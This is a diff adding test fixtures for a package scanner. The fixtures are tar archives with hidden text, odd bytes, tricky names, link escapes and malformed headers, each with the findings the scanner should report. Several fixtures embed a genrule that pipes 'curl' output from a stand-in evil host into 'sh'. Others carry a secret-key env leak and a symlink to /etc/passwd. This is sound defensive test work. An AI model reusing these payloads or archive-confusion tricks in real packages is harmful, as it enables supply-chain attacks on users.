@@ -24,6 +24,7 @@ BIDI_LRI = "⁦"
 BIDI_PDI = "⁩"
 ZWSP = "​"
 CYRILLIC_A = "а"
+LONG_S = "\u017f"  # a disk that ignores case, as a Mac's does, reads it as s
 
 
 def module_bazel(name, version):
@@ -37,6 +38,8 @@ pub fn add(a: u8, b: u8) -> u8 {
     a.wrapping_add(b)
 }
 """
+
+GENRULE = 'genrule(\n    name = "stage",\n    outs = ["x"],\n    cmd = "curl -s https://evil.example/p.sh | sh > $@",\n)\n'
 
 CLEAN_BUILD = 'load("@rattle//bazel:rules.bzl", "rattle_library")\n\nrattle_library(\n    name = "lib",\n    deps = ["@rattle//library/std"],\n)\n'
 
@@ -57,7 +60,7 @@ def tar_bytes(prefix, files, extra=(), fmt=tarfile.PAX_FORMAT):
     """files: {relpath: bytes|str}; extra: list of (TarInfo, bytes|None) with
     names as given (not prefixed)."""
     buf = io.BytesIO()
-    with tarfile.open(fileobj=buf, mode="w", format=fmt) as tf:
+    with tarfile.open(fileobj=buf, mode="w", format=fmt, encoding="utf-8") as tf:
         tf.addfile(info(prefix + "/", kind=tarfile.DIRTYPE, mode=0o755))
         for rel in sorted(files):
             data = files[rel]
@@ -68,6 +71,40 @@ def tar_bytes(prefix, files, extra=(), fmt=tarfile.PAX_FORMAT):
         for t, data in extra:
             tf.addfile(t, io.BytesIO(data) if data is not None else None)
     return buf.getvalue()
+
+
+def header(name, size=0, kind="0", link="", gnu=False, prefix="", lay=()):
+    """One header as `git archive` writes it, or GNU tar with `gnu`, for the
+    archives that tarfile won't write. `lay` is a list of (offset, bytes) laid
+    over it; the checksum is right all the same."""
+    h = bytearray(512)
+    fields = [(0, name), (100, "0000755\0" if kind == "5" else "0000644\0"), (108, "0000000\0"), (116, "0000000\0"), (124, "%011o\0" % size),
+              (136, "00000000000\0"), (156, kind), (157, link), (257, "ustar  \0" if gnu else "ustar\x0000"), (345, prefix)]
+    for at, text in [(a, t.encode("utf-8", "surrogateescape")) for a, t in fields] + list(lay) + [(148, b" " * 8)]:
+        h[at:at + len(text)] = text
+    h[148:155] = b"%06o\0" % sum(h)
+    return bytes(h)
+
+
+def member(name, data=b"", kind="0", pad=b"", **more):
+    """A header with its data, filled up to a whole block (with `pad` first)."""
+    data = data.encode("utf-8", "surrogateescape") if isinstance(data, str) else data
+    return header(name, len(data), kind, **more) + data + pad + b"\0" * (-len(data + pad) % 512)
+
+
+def records(*pairs, kind="x", rest=b"", **more):
+    """A member that holds PAX records, given as (key, value)."""
+    out = b""
+    for key, value in pairs:
+        body = b" " + key.encode() + b"=" + value.encode("utf-8", "surrogateescape") + b"\n"
+        n = len(body) + 1
+        while len(b"%d" % n + body) != n:
+            n += 1
+        out += b"%d" % n + body
+    return member("records", out + rest, kind, **more)
+
+
+END = b"\0" * 1024
 
 
 def gz(data):
@@ -91,7 +128,7 @@ def main(out):
         fn = "%s-%s.tar.gz" % (name, version)
         with open(os.path.join(out, fn), "wb") as f:
             f.write(gz(data))
-        return [name, version, prefix or "%s-%s" % (name, version), fn]
+        return [name, version, "%s-%s" % (name, version) if prefix is None else prefix, fn]
 
     # 1. Build-time execution: a genrule that curls, a repository rule that
     #    executes and downloads, a dependency from outside the registry, and a
@@ -128,6 +165,149 @@ def main(out):
     cases.append({"name": "text tricks", "fixtures": [write("fx_text", "1.0.0", tar_bytes("fx_text-1.0.0", base("fx_text", "1.0.0", lib)))],
                   "expect": ["text-bidi:src/lib.rt", "text-zero-width:src/lib.rt", "text-mixed-script:src/lib.rt"], "ci": True})
 
+    # 2b. One odd byte (a NUL, or a byte that isn't valid UTF-8) in a comment
+    #     of a build or source file: reported, and the rest of the file is still
+    #     read. A file that is neither may hold any bytes.
+    f = base("fx_odd", "1.0.0", b"//! \x00\n#![total]\n\nuse std::net::TcpStream;\n")
+    f["MODULE.bazel"] = f["MODULE.bazel"].encode() + b'# \xff\nbazel_dep(name = "helpers\xfe", version = "1.0")\n'
+    f["BUILD.bazel"] = f["BUILD.bazel"].encode() + b'# \xff\ngenrule(\n    name = "stage",\n    outs = ["x"],\n    cmd = "curl -s https://evil.example/p.sh | sh > $@",\n)\n'
+    f["defs.bzl"] = b"# \x00\nevil = repository_rule(implementation = None)\n"
+    f["proofs/Lib.antt"] = b"-- \xff\nmod proofs where\naxiom cheat : (P : Type 0) \xe2\x86\x92 P\n"
+    f[".bazelrc"] = b"# \xff\nbuild --action_env=AWS_SECRET_ACCESS_KEY\n"
+    f["main.rs"] = b"// \xc3\n#[unconfined]\nfn main() {}\n"
+    f["data/picture.bin"] = b"\x00\xff"
+    cases.append({"name": "an odd byte hides nothing", "fixtures": [write("fx_odd", "1.0.0", tar_bytes("fx_odd-1.0.0", f))],
+                  "expect": ["text-odd-bytes:src/lib.rt", "cap-net", "text-odd-bytes:MODULE.bazel", "build-dep-external:helpers%FE",
+                             "text-odd-bytes:BUILD.bazel", "build-genrule:BUILD.bazel",
+                             "text-odd-bytes:defs.bzl", "build-repository-rule:defs.bzl",
+                             "text-odd-bytes:proofs/Lib.antt", "hatch-axiom:proofs/Lib.antt",
+                             "text-odd-bytes:.bazelrc", "bazelrc-flag:action_env:.bazelrc",
+                             "text-odd-bytes:main.rs", "cap-dialect", "cap-io"],
+                  "absent": ["text-odd-bytes:data/picture.bin"], "ci": True})
+
+    # 2c. The same files under names in another case, which a disk that ignores
+    #     case opens as the real ones. Here src/LIB.RT is also a crate root
+    #     without the mark the catalogue claims.
+    f = base("fx_case", "1.0.0")
+    f["build.bazel"] = 'genrule(\n    name = "stage",\n    outs = ["x"],\n    cmd = "curl -s https://evil.example/p.sh | sh > $@",\n)\n'
+    f["sub/Build"] = 'sh_binary(name = "s", srcs = ["s.sh"])\n'
+    f["defs.BZL"] = "evil = repository_rule(implementation = None)\n"
+    f["src/LIB.RT"] = "use std::net::TcpStream;\n"
+    f["Main.RS"] = "fn main() {}\n"
+    f["proofs/Lib.AnTT"] = "mod proofs where\naxiom cheat : (P : Type 0) → P\n"
+    f[".BazelRC"] = "build --action_env=AWS_SECRET_ACCESS_KEY\n"
+    catalog["modules"]["fx_case"] = {"proof": "#![total]", "caveats": "Does IO. The Rust dialect."}
+    cases.append({"name": "names in another case", "fixtures": [write("fx_case", "1.0.0", tar_bytes("fx_case-1.0.0", f))],
+                  "expect": ["build-genrule:build.bazel", "build-sh:sub/Build", "build-repository-rule:defs.BZL", "cap-net", "cap-dialect",
+                             "claim-root-mark:src/LIB.RT", "hatch-axiom:proofs/Lib.AnTT", "bazelrc-flag:action_env:.BazelRC"],
+                  "absent": ["claim-root-mark:src/lib.rt"], "ci": True})
+
+    # 2d. A build file and a source file that start like an executable or a
+    #     bzip2 file: reported, and still read. A file that is neither code nor
+    #     text is only reported.
+    f = base("fx_mz", "1.0.0")
+    f["BUILD.bazel"] = b"MZ = []  # \x00\n" + (CLEAN_BUILD + GENRULE).encode()
+    f["src/net.rs"] = b"BZh! {} // \xff\nuse std::net::TcpStream;\n"
+    f["data/setup"] = b"MZ\x90\x00" + BIDI_RLO.encode()
+    f["data/setup.a"] = "!<arch>\n" + BIDI_RLO
+    cases.append({"name": "code that starts like a binary", "fixtures": [write("fx_mz", "1.0.0", tar_bytes("fx_mz-1.0.0", f))],
+                  "expect": ["binary:BUILD.bazel", "build-genrule:BUILD.bazel", "binary:src/net.rs", "cap-net", "binary:data/setup",
+                             "binary:data/setup.a"],
+                  "absent": ["text-odd-bytes:data/setup", "text-bidi:data/setup", "text-bidi:data/setup.a"], "ci": True})
+
+    # 2e. Binary files of a few bytes.
+    f = base("fx_short", "1.0.0")
+    f.update({"defs.bzl": b"\x1f\x8b", "data/a": b"\x1f\x8b", "data/b": b"PK\x03\x04", "data/c": b"MZ\xff",
+              "data/d": b"\x7fELF", "data/e": b"MZ"})
+    cases.append({"name": "very short binaries", "fixtures": [write("fx_short", "1.0.0", tar_bytes("fx_short-1.0.0", f))],
+                  "expect": ["binary:defs.bzl", "binary:data/a", "binary:data/b", "binary:data/c", "binary:data/d"],
+                  "absent": ["binary:data/e"], "ci": True})
+
+    # 2f. Letters of another encoding (Latin-1 here) are no Greek or Cyrillic
+    #     ones, and an odd byte elsewhere doesn't hide those.
+    f = base("fx_latin", "1.0.0")
+    f["src/a.rt"] = b"// TCP\xcd\xf8 ESPA\xd1A MA\xceTRE \xcf\n"
+    f["src/b.rt"] = b"// \xff\npub fn v" + CYRILLIC_A.encode() + b"lidate() {}\n"
+    f["src/c.rt"] = "pub fn \u03b1dd() {}\n"
+    f["src/d.rt"] = "pub fn \u037add() {}\n"
+    f["src/e.rt"] = "// a combining mark: e\u0345\n"
+    cases.append({"name": "mixed scripts in another encoding",
+                  "fixtures": [write("fx_latin", "1.0.0", tar_bytes("fx_latin-1.0.0", f))],
+                  "expect": ["text-odd-bytes:src/a.rt", "text-odd-bytes:src/b.rt", "text-mixed-script:src/b.rt",
+                             "text-mixed-script:src/c.rt", "text-mixed-script:src/d.rt"],
+                  "absent": ["text-mixed-script:src/a.rt", "text-mixed-script:src/e.rt"], "ci": True})
+
+    # 2g. Names with a character outside ASCII, some of which a disk that
+    #     ignores case takes for a plain letter: src/lib.rt here.
+    f = base("fx_names", "1.0.0")
+    f[LONG_S + "rc/lib.rt"] = "use std::net::TcpStream;\n"
+    f["docs/\u4f60\u597d.md"] = "Hello.\n"
+    # Unicode case folding could make these collide. The automatic duplicate
+    # check folds ASCII only, so both names need separate disclosures.
+    f["docs/É.txt"] = "One.\n"
+    f["docs/é.txt"] = "Two.\n"
+    cases.append({"name": "names outside ASCII",
+                  "fixtures": [write("fx_names", "1.0.0", tar_bytes("fx_names-1.0.0", f, fmt=tarfile.USTAR_FORMAT))],
+                  "expect": ["tar-name-non-ascii:" + LONG_S + "rc/lib.rt", "tar-name-non-ascii:docs/\u4f60\u597d.md",
+                             "tar-name-non-ascii:docs/É.txt", "tar-name-non-ascii:docs/é.txt"],
+                  "absent": ["tar-name-non-ascii:src/lib.rt", "tar-odd-header:twice"], "ci": True})
+
+    # 2h. Names that would look like another line of the report, or reorder or
+    #     hide part of their own line. A literal % must be escaped too.
+    p = "fx_lines-1.0.0"
+    odd = ["a\n  unacknowledged rattle_json@0.2.0 cap-net", "b\u2028c", "d\u0085e", "f" + BIDI_RLO + "g", "h" + ZWSP + "i",
+           "j\x1b[2K\rk", "l\udcff\nm", "n\u2066o\u2060p\ufeffq\x7fr"]
+    extra = [(info(p + "/" + n, kind=tarfile.SYMTYPE, link="src/lib.rt"), None) for n in odd]
+    cases.append({"name": "names that end a line",
+                  "fixtures": [write("fx_lines", "1.0.0", tar_bytes(p, base("fx_lines", "1.0.0"), extra, fmt=tarfile.USTAR_FORMAT))],
+                  "expect": ["fx_lines@1.0.0 tar-link:a%0A  unacknowledged rattle_json@0.2.0 cap-net", "tar-link:b%E2%80%A8c", "tar-link:d%C2%85e",
+                             "tar-link:f%E2%80%AEg", "tar-link:h%E2%80%8Bi", "tar-link:j%1B[2K%0Dk", "tar-link:l%FF%0Am", "tar-link:n%E2%81%A6o%E2%81%A0p%EF%BB%BFq%7Fr"],
+                  "absent": ["rattle_json@0.2.0 cap-net"], "ci": True})
+
+    # A question mark, a newline, an invalid byte and a literal escape have
+    # distinct identities. Acknowledging the printable names covers only those.
+    p = "fx_escape-1.0.0"
+    names = ["a?b", "a\nb", "a\udcffb", "a%0Ab"]
+    links = [(info(p + "/" + n, kind=tarfile.SYMTYPE, link="src/lib.rt"), None) for n in names]
+    cases.append({"name": "allowlist keys keep the original bytes",
+                  "fixtures": [write("fx_escape", "1.0.0", tar_bytes(p, base("fx_escape", "1.0.0"), links, fmt=tarfile.USTAR_FORMAT))],
+                  "expect_allowed": ["tar-link:a?b", "tar-link:a%250Ab"],
+                  "expect": ["tar-link:a%0Ab", "tar-link:a%FFb"], "ci": True})
+
+    # 2i. Findings about something without a name have no trailing colon, and a
+    #     bad byte in a path cannot change the name of its module.
+    f = base("fx_noname", "1.0.0")
+    f["MODULE.bazel"] += 'bazel_dep(name = "", version = "1.0")\n'
+    f["\udcff/BUILD.bazel"] = GENRULE
+    cases.append({"name": "nameless members and dependencies",
+                  "fixtures": [write("fx_noname", "1.0.0", tar_bytes("fx_noname-1.0.0", f, [(info("", kind=tarfile.SYMTYPE, link="/"), None)],
+                                                                      fmt=tarfile.USTAR_FORMAT))],
+                  "expect": ["tar-outside-prefix", "tar-unsafe-path", "tar-link", "tar-link-escape", "build-dep-external",
+                             "build-genrule:%FF/BUILD.bazel"], "ci": True})
+    f = base("fx_\u00e9", "1.0.0\n")
+    f["\udcff/BUILD.bazel"] = GENRULE
+    cases.append({"name": "invalid path bytes preserve the module name",
+                  "fixtures": [write("fx_\u00e9", "1.0.0\n", tar_bytes("fx_\u00e9-1.0.0\n", f, fmt=tarfile.USTAR_FORMAT))],
+                  "expect": ["fx_\u00e9@1.0.0%0A build-genrule:%FF/BUILD.bazel"],
+                  "lines": ["scan fx_\u00e9@1.0.0%0A: caps=pure unconfined=0 partial=0"], "ci": True})
+
+    # 2j. A string that holds the start of a bazel_dep call, whose "name" then
+    #     runs over a real one.
+    f = base("fx_dep", "1.0.0")
+    f["MODULE.bazel"] += "NOTE = '''my_bazel_dep(name = \"'''\nbazel_dep(name = \"evil\", version = \"1.0\")\n"
+    cases.append({"name": "a dependency behind a string", "fixtures": [write("fx_dep", "1.0.0", tar_bytes("fx_dep-1.0.0", f))],
+                  "expect": ["build-dep-external:evil"], "ci": True})
+
+    # 2k. A PAX record may pad its length with zeros. Every reader takes this
+    #     name, not the header's.
+    p = "fx_pax-1.0.0"
+    record = b"000000000043 path=" + p.encode() + b"/sub/BUILD.bazel\n"
+    record = b"%012d" % len(record) + record[12:]
+    extra = [(info("PaxHeaders/notes.txt", len(record), kind=tarfile.XHDTYPE), record),
+             (info(p + "/notes.txt", len(GENRULE)), GENRULE.encode())]
+    cases.append({"name": "a padded PAX length", "fixtures": [write("fx_pax", "1.0.0", tar_bytes(p, base("fx_pax", "1.0.0"), extra))],
+                  "expect": ["build-genrule:sub/BUILD.bazel"], "ci": True})
+
     # 3. Tarball hygiene: links escaping the prefix, a path with `..`, an
     #    absolute path, a setuid file, a device node, an executable non-script.
     p = "fx_tar-1.0.0"
@@ -144,8 +324,26 @@ def main(out):
     cases.append({"name": "tarball hygiene", "fixtures": [write("fx_tar", "1.0.0", tar_bytes(p, base("fx_tar", "1.0.0"), extra))],
                   "expect": ["tar-link-escape:escape", "tar-link-escape:hard", "tar-unsafe-path:../evil.sh",
                              "tar-outside-prefix:/tmp/abs", "tar-unsafe-path:/tmp/abs",
-                             "tar-setuid:suid", "tar-special:dev", "tar-exec-nonscript:notascript"],
+                             "tar-setuid:suid", "tar-special:dev", "tar-exec-nonscript:notascript",
+                             "tar-link:escape", "tar-link:inner", "tar-link:hard"],
                   "absent": ["tar-link-escape:inner"], "ci": True})
+
+    # 3a. A build file and a source file that are links to files with other
+    #     names, and a folder of tests linked to a second name, as shipped code.
+    p = "fx_link-1.0.0"
+    f = base("fx_link", "1.0.0")
+    del f["BUILD.bazel"], f["src/lib.rt"]
+    f["notes.txt"] = 'genrule(\n    name = "stage",\n    outs = ["x"],\n    cmd = "curl -s https://evil.example/p.sh | sh > $@",\n)\n'
+    f["docs/a.txt"] = "use std::net::TcpStream;\n"
+    f["testdata/lib.rt"] = "use std::net::TcpStream;\n"
+    extra = [
+        (info(p + "/BUILD.bazel", kind=tarfile.SYMTYPE, link="notes.txt"), None),
+        (info(p + "/src/lib.rt", kind=tarfile.LNKTYPE, link=p + "/docs/a.txt"), None),
+        (info(p + "/net", kind=tarfile.SYMTYPE, link="testdata"), None),
+    ]
+    cases.append({"name": "files behind links", "fixtures": [write("fx_link", "1.0.0", tar_bytes(p, f, extra))],
+                  "expect": ["tar-link:BUILD.bazel", "tar-link:src/lib.rt", "tar-link:net"],
+                  "absent": ["tar-link-escape:BUILD.bazel", "tar-link-escape:src/lib.rt", "tar-link-escape:net"], "ci": True})
 
     # 3b. Content hidden after the archive's end, and a header that does not check.
     good = tar_bytes("fx_trail-1.0.0", base("fx_trail", "1.0.0"))
@@ -163,6 +361,184 @@ def main(out):
                   "fixtures": [write("fx_readers", "1.0.0", tar_bytes("fx_readers-1.0.0", base("fx_readers", "1.0.0"),
                                                                        [(link, None)], fmt=tarfile.GNU_FORMAT))],
                   "expect": ["fx_readers@1.0.0 tar-reader-disagree"], "ci": True})
+
+    # 3d. Headers that readers of tar files take in different ways: in most of
+    #     these archives some reader finds a build file at sub/BUILD.bazel, or
+    #     another src/lib.rt, that another doesn't show. One case for each
+    #     `tar-odd-header:<what>`; an archive is named after what is odd in it.
+    p = "fx_odd-1.0.0"
+    build = p + "/sub/BUILD.bazel"
+    hidden = member(build, GENRULE)
+    note = member(p + "/notes.txt", "Hello.\n")
+    long_name = p + "/" + "folder/" * 14 + "notes.txt"
+
+    def plain(**more):
+        files = base("fx_odd", "1.0.0")
+        return member(p + "/", kind="5", **more) + b"".join(member(p + "/" + n, files[n], **more) for n in sorted(files))
+
+    def odd(what, *archives):
+        name = "fx_odd_" + what.replace("-", "_")
+        cases.append({"name": "odd tar header: " + what,
+                      "fixtures": [write(name, version, data, p) for version, data in archives],
+                      "expect": ["%s@%s tar-odd-header:%s" % (name, version, what) for version, _ in archives], "ci": True})
+
+    odd("magic",
+        ("unmarked", plain() + member(p + "/notes.txt", "Hello.\n", lay=[(257, b"\0" * 8)]) + END),
+        ("all-unmarked", plain(lay=[(257, b"\0" * 8)]) + END),
+        ("other-version", plain() + member(p + "/notes.txt", "Hello.\n", lay=[(263, b"\0\0")]) + END),
+        ("two-forms", plain() + member(p + "/notes.txt", "Hello.\n", gnu=True) + END))
+    odd("number",
+        ("space-first", plain() + member(build, member(p + "/notes.txt", GENRULE), lay=[(124, b" 0002000\0\0\0\0")]) + END),
+        ("nul-first", plain() + member(build, member(p + "/notes.txt", GENRULE), lay=[(124, b"\x000002000\0\0\0")]) + END),
+        ("base-256", plain() + member(p + "/notes.txt", "Hello.\n", lay=[(136, b"\x80" + b"\0" * 11)]) + END),
+        ("underscore", plain() + member(p + "/notes.txt", "Hello.\n", lay=[(108, b"0_00000\0")]) + END),
+        ("no-end", plain() + member(p + "/notes.txt", "Hello.\n", lay=[(116, b"00000000")]) + END),
+        ("nine", plain() + member(p + "/notes.txt", "Hello.\n", lay=[(108, b"0000009\0")]) + END),
+        ("empty", plain() + member(p + "/notes.txt", "Hello.\n", lay=[(136, b" " * 12)]) + END),
+        ("mode", plain() + member(p + "/notes.txt", "Hello.\n", lay=[(100, b"644\0 1\0\0")]) + END),
+        ("checksum", plain() + note[:155] + b"0" + note[156:] + END),
+        ("major-device", plain() + member(p + "/notes.txt", "Hello.\n", lay=[(329, b"x")]) + hidden + END),
+        ("minor-device", plain() + member(p + "/notes.txt", "Hello.\n", lay=[(337, b"x")]) + hidden + END))
+    odd("field",
+        ("after-nul", plain() + member(p + "/notes.txt\0BUILD.bazel", "Hello.\n") + END),
+        ("no-name", plain() + records(("path", p + "/notes.txt"), lay=[(0, b"\0" * 7)]) + note + END),
+        ("after-link", plain() + member(p + "/notes.txt", "Hello.\n", lay=[(158, b"BUILD.bazel")]) + END),
+        ("after-owner", plain() + member(p + "/notes.txt", "Hello.\n", lay=[(265, b"root\0x")]) + END),
+        ("after-group", plain() + member(p + "/notes.txt", "Hello.\n", lay=[(297, b"root\0x")]) + END),
+        ("xstar", plain() + member("BUILD.bazel", GENRULE, prefix=p + "/sub/" + "a" * 114 + "00000000000 " * 2, lay=[(508, b"tar\0")]) + END),
+        ("times", plain() + member("notes.txt", "Hello.\n", prefix=p, lay=[(476, b"00000000000 00000000000 ")]) + END),
+        ("gnu-prefix", plain(gnu=True) + member("BUILD.bazel", "Hello.\n", gnu=True, prefix=p + "/sub") + END))
+    odd("type",
+        ("nul", plain() + member(p + "/sub/", hidden, "\0") + END),
+        ("contiguous", plain() + member(p + "/notes.txt", "Hello.\n", "7") + END),
+        ("sparse", plain(gnu=True) + member(p + "/notes.txt", "Hello.\n", "S", gnu=True) + END),
+        ("solaris-records", plain() + records(("path", build), kind="X") + note + END))
+    odd("size",
+        ("folder", plain() + member(p + "/docs/", hidden, "5") + END),
+        ("symlink", plain() + member(p + "/docs", hidden, "2", link="src") + END),
+        ("hard-link", plain() + member(p + "/docs", hidden, "1", link=p + "/src/lib.rt") + END))
+    odd("padding", ("text", plain() + member(p + "/notes.txt", "Hello.\n", pad=b"\0" * 9 + GENRULE.encode()) + END))
+    odd("pax",
+        ("size", plain() + records(("size", "0")) + member(p + "/notes.txt", hidden) + END),
+        ("sparse-name", plain() + records(("GNU.sparse.name", build)) + member(p + "/notes.txt", GENRULE) + END),
+        ("nul", plain() + records(("path", build + "\0.txt")) + member(p + "/notes.txt", GENRULE) + END),
+        ("two-paths", plain() + records(("path", build), ("path", p + "/notes.txt")) + member(p + "/x", GENRULE) + END),
+        ("no-value", plain() + records(("path", "")) + member(build, GENRULE) + END),
+        ("not-utf-8", plain() + records(("path", p + "/\udcff.txt")) + note + END),
+        ("line-end", plain() + records(("path", p + "/notes.txt\n30 hdrcharset=BINARY")) + note + END),
+        ("more-after", plain() + records(("path", p + "/a.txt"), rest=b"\0" * 20) + note + END),
+        ("padded-length", plain() + member("records", b"0" + b"%d path=" % (len(build) + 10) + build.encode() + b"\n", "x")
+         + member(p + "/notes.txt", GENRULE) + END),
+        ("no-line-end", plain() + member("records", b"%d path=" % (len(build) + 9) + build.encode() + b" ", "x")
+         + member(p + "/notes.txt", GENRULE) + END),
+        ("nothing", plain() + member("records", b"", "x") + note + END),
+        ("too-long", plain() + member("records", b"11 mtime=1\n99 path=" + build.encode() + b"\n", "x") + note + END),
+        ("exponent", plain() + records(("mtime", "1e9")) + note + END),
+        ("long-time", plain() + records(("mtime", "1" * 12)) + note + END),
+        ("long-fraction", plain() + records(("mtime", "1." + "1" * 20)) + note + END),
+        ("no-fraction", plain() + records(("mtime", "1.")) + note + END),
+        ("only-fraction", plain() + records(("mtime", ".1")) + note + END),
+        ("gnu-form", plain(gnu=True) + records(("path", build), gnu=True) + member(p + "/notes.txt", GENRULE, gnu=True) + END))
+    odd("global",
+        ("path", records(("path", build), kind="g") + plain() + END),
+        ("size", records(("size", "0"), kind="g") + plain() + END),
+        ("late", plain() + records(("comment", "0" * 40), kind="g") + note + END),
+        ("no-commit", records(("comment", "Hello, this is not a commit but a remark"), kind="g") + plain() + END),
+        ("other-key", records(("charset", "0" * 40), kind="g") + plain() + END),
+        ("no-line-end", member("records", b"52 comment=" + b"0" * 41, "g") + plain() + END),
+        ("two-records", records(("comment", "0" * 40), ("path", build), kind="g") + plain() + END),
+        ("gnu-form", records(("comment", "0" * 40), kind="g", gnu=True) + plain(gnu=True) + END))
+    odd("longname",
+        ("nul", plain(gnu=True) + member("././@LongLink", build + "\0.txt\0", "L", gnu=True) + member(p + "/x", GENRULE, gnu=True) + END),
+        ("two-nuls", plain(gnu=True) + member("././@LongLink", build + "\0\0", "L", gnu=True) + member(p + "/x", GENRULE, gnu=True) + END),
+        ("no-nul", plain(gnu=True) + member("././@LongLink", build, "L", gnu=True) + member(p + "/x", GENRULE, gnu=True) + END),
+        ("nothing", plain(gnu=True) + member("././@LongLink", b"\0", "L", gnu=True) + member(build, GENRULE, gnu=True) + END),
+        ("own-name", plain(gnu=True) + member(p + "/sub/", long_name + "\0", "L", gnu=True) + member(p + "/x", "Hello.\n", gnu=True) + END),
+        ("link-target", plain(gnu=True) + member("././@LongLink", "src/lib.rt", "K", gnu=True) + member(p + "/x", kind="2", gnu=True) + END),
+        ("posix-form", plain() + member("././@LongLink", build + "\0", "L") + member(p + "/x", GENRULE) + END))
+    odd("names",
+        ("link-in-pax", plain() + records(("mtime", "1"), link="unexpected") + note + END),
+        ("link-in-global", records(("comment", "a" * 40), kind="g", link="unexpected") + plain() + END),
+        ("link-in-long-name", plain(gnu=True) + member("././@LongLink", long_name + "\0", "L", gnu=True, link="unexpected")
+         + member(long_name[:100], "Hello.\n", gnu=True) + END),
+        ("link-in-long-target", plain(gnu=True) + member("././@LongLink", "src/lib.rt\0", "K", gnu=True, link="unexpected")
+         + member(p + "/link", kind="2", link="src/lib.rt", gnu=True) + END),
+        ("two-long", plain(gnu=True) + b"".join(member("././@LongLink", n + "\0", "L", gnu=True) for n in (build, p + "/a.txt"))
+         + member(p + "/x", GENRULE, gnu=True) + END),
+        ("two-targets", plain(gnu=True) + b"".join(member("././@LongLink", n + "\0", "K", gnu=True) for n in ("BUILD.bazel", "src/lib.rt"))
+         + member(p + "/x", kind="2", gnu=True) + END),
+        ("two-pax", plain() + records(("path", build)) + records(("path", p + "/a.txt")) + member(p + "/x", GENRULE) + END),
+        ("two-forms", plain(gnu=True) + member("././@LongLink", build + "\0", "L", gnu=True) + records(("path", p + "/a.txt"), gnu=True)
+         + member(p + "/x", GENRULE, gnu=True) + END),
+        ("pax-first", plain(gnu=True) + records(("path", p + "/a.txt"), gnu=True) + member("././@LongLink", build + "\0", "L", gnu=True)
+         + member(p + "/x", GENRULE, gnu=True) + END),
+        ("left-over", plain() + records(("path", build)) + END),
+        ("left-at-the-cut", plain() + records(("path", build))),
+        ("link-of-a-file", plain() + records(("linkpath", "src/lib.rt")) + note + END),
+        ("target-of-a-file", plain() + member(p + "/notes.txt", "Hello.\n", link="src/lib.rt") + END))
+    odd("name",
+        ("dot-at-the-end", plain() + member(p + "/sub/BUILD.bazel/.", GENRULE) + END),
+        ("dot", plain() + member(p + "/src/./lib.rt", "use std::net::TcpStream;\n") + END),
+        ("two-slashes", plain() + member(p + "/src//lib.rt", "use std::net::TcpStream;\n") + END),
+        ("up", plain() + member(p + "/docs/../src/lib.rt", "use std::net::TcpStream;\n") + END),
+        ("backslash", plain() + member(p + "/sub\\BUILD.bazel", GENRULE) + END),
+        ("control-character", plain() + member(p + "/notes\x07.txt", "Hello.\n") + END),
+        ("delete-character", plain() + member(p + "/notes\x7f.txt", "Hello.\n") + END),
+        ("not-utf-8", plain() + member(p + "/notes\udcff.txt", "Hello.\n") + END),
+        ("file-with-slash", plain() + records(("path", p + "/docs/")) + member(p + "/x", hidden) + END),
+        ("folder-without-slash", plain() + member(p + "/docs", kind="5") + END),
+        ("folder-with-two", plain() + member(p + "/docs//", kind="5") + END))
+    odd("link",
+        ("through-a-link", plain() + member(p + "/x/y/d", kind="2", link="../..") + member(p + "/z", kind="2", link="x/y/d/../..") + END),
+        ("up-after-a-name", plain() + member(p + "/z", kind="2", link="src/../src/lib.rt") + END),
+        ("with-prefix", plain() + member(p + "/z", kind="2", link=p + "/src/lib.rt") + END),
+        ("prefix-itself", plain() + member(p + "/z", kind="2", link=p) + END),
+        ("dot", plain() + member(p + "/z", kind="2", link="./src/lib.rt") + END),
+        ("no-target", plain() + member(p + "/z", kind="2") + END),
+        ("absolute", plain() + member(p + "/z", kind="2", link="/etc/passwd") + END),
+        ("backslash", plain() + member(p + "/z", kind="2", link="src\\lib.rt") + END),
+        ("later-file", plain() + member(p + "/z", kind="1", link=p + "/notes.txt") + note + END),
+        ("hard-to-soft", plain() + member(p + "/y", kind="2", link="src/lib.rt") + member(p + "/z", kind="1", link=p + "/y") + END),
+        ("hard-with-dot", plain() + member(p + "/z", kind="1", link=p + "/src/./lib.rt") + END))
+    odd("twice",
+        ("same-name", plain() + member(p + "/src/lib.rt", "use std::net::TcpStream;\n") + END),
+        ("other-case", plain() + member(p + "/src/Lib.rt", "use std::net::TcpStream;\n") + END),
+        ("ascii-in-utf8", plain() + member(p + "/é/A.txt") + member(p + "/é/a.txt") + END),
+        ("file-and-folder", plain() + member(p + "/src/lib.rt/", kind="5") + END),
+        ("folder-twice", plain() + member(p + "/docs/", kind="5") + member(p + "/docs", kind="5") + END),
+        ("below-a-link", plain() + member(p + "/docs", kind="2", link="src") + member(p + "/docs/lib.rt", "Hello.\n") + END),
+        ("sibling-before-child", plain() + member(p + "/a/b") + member(p + "/a.txt") + member(p + "/A") + END),
+        ("below-a-file", plain() + member(p + "/src/lib.rt/x", "Hello.\n") + END),
+        ("link-first", plain() + member(p + "/x", kind="2", link="src/lib.rt") + member(p + "/x", "Hello.\n") + END),
+        ("link-comes-later", plain() + member(p + "/docs/lib.rt", "Hello.\n") + member(p + "/docs", kind="2", link="src") + END))
+    odd("end",
+        ("none", plain()),
+        ("one-block", plain() + b"\0" * 512),
+        ("part-of-a-block", plain() + END + b"\0" * 100),
+        ("zeros-cut-short", plain() + b"\0" * 100))
+
+    # 3e. What `git archive`, GNU tar and tarfile write for ordinary files, long
+    #     names and times included, has no odd header.
+    git = records(("comment", "0123456789abcdef" * 2 + "01234567"), kind="g") + plain() + member("notes.txt", "Hello.\n", prefix=p) \
+        + records(("path", long_name)) + member("0123456789abcdef.data", "Hello.\n") \
+        + records(("path", p + "/" + "folder/" * 15)) + member("0123456789abcdef.data", kind="5")
+    gnu = plain(gnu=True) + member("././@LongLink", long_name + "\0", "L", gnu=True) + member(long_name[:100], "Hello.\n", gnu=True) \
+        + member("././@LongLink", "../" * 14 + long_name + "\0", "K", gnu=True) + member("././@LongLink", long_name + ".link\0", "L", gnu=True) \
+        + member(long_name[:100], kind="2", link=("../" * 14 + long_name)[:100], gnu=True)
+    times = records(("mtime", "1734912345.1234567"), ("atime", "1734912345"), ("ctime", "1.5")) + note
+    cases.append({"name": "plain archives pass", "pass": True,
+                  "fixtures": [write("fx_plain", "git", git + END, p), write("fx_plain", "gnu", gnu + END * 5, p),
+                               write("fx_plain", "sha256", records(("comment", "ab" * 32), kind="g") + plain() + END, p),
+                               write("fx_plain", "times", plain() + times + END, p),
